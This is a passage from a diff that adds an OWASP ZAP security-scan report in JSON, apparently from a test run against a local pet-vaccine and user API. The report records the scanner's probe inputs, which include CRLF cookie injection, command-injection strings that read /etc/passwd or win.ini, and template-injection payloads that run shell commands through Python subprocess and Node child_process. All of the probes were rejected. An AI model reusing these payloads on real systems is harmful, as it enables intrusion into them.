+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"any\\r\\nSet-cookie: Tamper=552e7b69-c170-4eff-a263-1078c21e5f68\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "18459",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"any\\r\\nSet-cookie: Tamper=552e7b69-c170-4eff-a263-1078c21e5f68\\r\\n\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11211",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"cat \/etc\/passwd\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11248",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"get-help\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2936",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"http:\/\/\\\\8426484068870340938.owasp.org\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1255",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"http:\/\/www.google.com\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1245",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"http:\/\/www.google.com\/\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1258",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"http:\/\/www.google.com\/search?q=ZAP\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1252",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"http:\/\/www.google.com:80\/\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1262",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"http:\/\/www.google.com:80\/search?q=ZAP\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2915",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"https:\/\/8426484068870340938%2eowasp%2eorg\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2912",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"https:\/\/8426484068870340938.owasp.org\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2923",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"https:\/\/8426484068870340938.owasp.org\/?John Doe\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2933",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"https:\/\/\\\\8426484068870340938.owasp.org\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "8573",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"response.write(239,515*393,144)\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "17064",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"sLwQvmwWXMOynLCFOEHjaCxiXGaThLAOkfeFSWdTlBRjrynHQOATQRTlCtySGZMFmtLHQXVFKKDFmRAkeEArKOtdwIfvhRKFZnFsppFBKjkMyZFrESFEuRcTPnTFnuAFHwhIwsHZdOwJBpfsnBTeyFDHMTnVGOyhWexDLOOrEMbSemkrCmQKLgPFfYxlaGMOIaSjDhBqIrFXwUPwjnWBHqSbZBxQaDfyYSsOVKoHGiZkESpSfKwJpYsfMuxJRxGhQIQHFEtBGbmEFIgdvnnvntSGDWaTxeaxZUfWVmKLZbniafGxjMoUGBlZIBOxIFGdCQXiGPKKTKXXcfGZuZfeAFETFULbFRkAEQpnqVXyqOtDWKMmXVaYMMmFZXXBPyBRwKKDVVbvTUeWQcasOCALQPbqrdkGplcSQPXSffMvWHKqCcJwLAmKbrQNwWEdEgThhAOgnFOMTvvHIjHRthnkgrKCASxHMIKmIjmbMHOifXMZbCWDnVQEWCXrFOFLgAP)",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "19180",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"system-property('xsl:vendor')\/>\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "11228",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1271",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"www.google.com\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1265",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"www.google.com\/\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1274",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"www.google.com\/search?q=ZAP\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1267",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"www.google.com:80\/\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1278",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"www.google.com:80\/search?q=ZAP\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14328",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj 2971*4220 zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14359",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj#set($x=7103*6189)${x}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14338",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj#{2837*4315}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14334",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj${4335*3516}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14354",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj<%=1228*2378%>zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14361",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj<p th:text=\\\"${5636*2291}\\\"><\/p>zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14342",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{#9459*5603}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14331",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{6654*1194}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14344",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{@7967*2673}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14364",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{@math key=\\\"4838\\\" method=\\\"multiply\\\" operand=\\\"4067\\\"\/}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14366",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{{81370|add:14880}}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14348",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{{8267*7134}}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14351",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{{=1399*4287}}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "14368",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"zj{{print \\\"3914\\\" \\\"1980\\\"}}zj\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16444",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"{system(\\\"sleep 15\\\")}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16435",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"{{= global.process.mainModule.require('child_process').execSync('sleep 15').toString() }}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16439",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"{{\\\"\\\".__class__.__mro__[1].__subclasses__()[157].__repr__.__globals__.get(\\\"__builtins__\\\").get(\\\"__import__\\\")(\\\"subprocess\\\").check_output(\\\"sleep 15\\\")}}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16441",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"{{__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "16438",
+							"uri": "http://localhost:8080/api/users/10/fcm-token",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10\/fcm-token ()(\"{{range.constructor(\\\"return eval(\\\\\\\"global.process.mainModule.require('child_process').execSync('sleep 15').toString()\\\\\\\")\\\")()}}\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1715",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10 ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1562",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10 ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10 ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						}
+					],
+					"count": "199",
+					"systemic": false,
+					"solution": "",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "388",
+					"wascid": "20",
+					"sourceid": "36"
+				},
+				{
+					"pluginid": "10111",
+					"alertRef": "10111",
+					"alert": "Authentication Request Identified",
+					"name": "Authentication Request Identified",
+					"riskcode": "0",
+					"confidence": "3",
+					"riskdesc": "Informational (High)",
+					"desc": "<p>The given request has been identified as an authentication request. The 'Other Info' field contains a set of key=value lines which identify any relevant fields. If the request is in a context which has an Authentication Method set to \"Auto-Detect\" then this rule will change the authentication to match the request identified.</p>",
+					"instances":[ 
+						{
+							"id": "96",
+							"uri": "http://localhost:8080/api/auth/login",
+							"nodeName": "http:\/\/localhost:8080\/api\/auth\/login ()({email,password})",
+							"method": "POST",
+							"param": "email",
+							"attack": "",
+							"evidence": "password",
+							"otherinfo": "userParam=email\nuserValue=zaproxy@example.com\npasswordParam=password"
+						}
+					],
+					"count": "1",
+					"systemic": false,
+					"solution": "<p>This is an informational alert rather than a vulnerability and so there is nothing to fix.</p>",
+					"otherinfo": "<p>userParam=email</p><p>userValue=zaproxy@example.com</p><p>passwordParam=password</p>",
+					"reference": "<p>https://www.zaproxy.org/docs/desktop/addons/authentication-helper/auth-req-id/</p>",
+					"cweid": "-1",
+					"wascid": "-1",
+					"sourceid": "59"
+				},
+				{
+					"pluginid": "10049",
+					"alertRef": "10049-1",
+					"alert": "Non-Storable Content",
+					"name": "Non-Storable Content",
+					"riskcode": "0",
+					"confidence": "2",
+					"riskdesc": "Informational (Medium)",
+					"desc": "<p>The response contents are not storable by caching components such as proxy servers. If the response does not contain sensitive, personal or user-specific information, it may benefit from being stored and cached, to improve performance.</p>",
+					"instances":[ 
+						{
+							"id": "37",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10",
+							"method": "DELETE",
+							"param": "",
+							"attack": "",
+							"evidence": "DELETE ",
+							"otherinfo": ""
+						},
+						{
+							"id": "38",
+							"uri": "http://localhost:8080/api/users/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/users\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						},
+						{
+							"id": "0",
+							"uri": "http://localhost:8080/api/v3/api-docs",
+							"nodeName": "http:\/\/localhost:8080\/api\/v3\/api-docs",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						},
+						{
+							"id": "33",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "no-store",
+							"otherinfo": ""
+						},
+						{
+							"id": "35",
+							"uri": "http://localhost:8080/api/vacinas/10",
+							"nodeName": "http:\/\/localhost:8080\/api\/vacinas\/10 ()({name,description,species,dosagem,local_aplicacao,data_aplicacao,data_inicial,data_proxima,ciclos,animaisIds:[{}]})",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "PUT ",
+							"otherinfo": ""
+						}
+					],
+					"count": "5",
+					"systemic": true,
+					"solution": "<p>The content may be marked as storable by ensuring that the following conditions are satisfied:</p><p>The request method must be understood by the cache and defined as being cacheable (\"GET\", \"HEAD\", and \"POST\" are currently defined as cacheable)</p><p>The response status code must be understood by the cache (one of the 1XX, 2XX, 3XX, 4XX, or 5XX response classes are generally understood)</p><p>The \"no-store\" cache directive must not appear in the request or response header fields</p><p>For caching by \"shared\" caches such as \"proxy\" caches, the \"private\" response directive must not appear in the response</p><p>For caching by \"shared\" caches such as \"proxy\" caches, the \"Authorization\" header field must not appear in the request, unless the response explicitly allows it (using one of the \"must-revalidate\", \"public\", or \"s-maxage\" Cache-Control response directives)</p><p>In addition to the conditions above, at least one of the following conditions must also be satisfied by the response:</p><p>It must contain an \"Expires\" header field</p><p>It must contain a \"max-age\" response directive</p><p>For \"shared\" caches such as \"proxy\" caches, it must contain a \"s-maxage\" response directive</p><p>It must contain a \"Cache Control Extension\" that allows it to be cached</p><p>It must have a status code that is defined as cacheable by default (200, 203, 204, 206, 300, 301, 404, 405, 410, 414, 501).</p>",
+					"otherinfo": "",
+					"reference": "<p>https://datatracker.ietf.org/doc/html/rfc7234</p><p>https://datatracker.ietf.org/doc/html/rfc7231</p><p>https://www.w3.org/Protocols/rfc2616/rfc2616-sec13.html</p>",
+					"cweid": "524",
+					"wascid": "13",
+					"sourceid": "8"
+				}
+			]
+		}
+	],
+	"sequences":[
+	]
+
+}
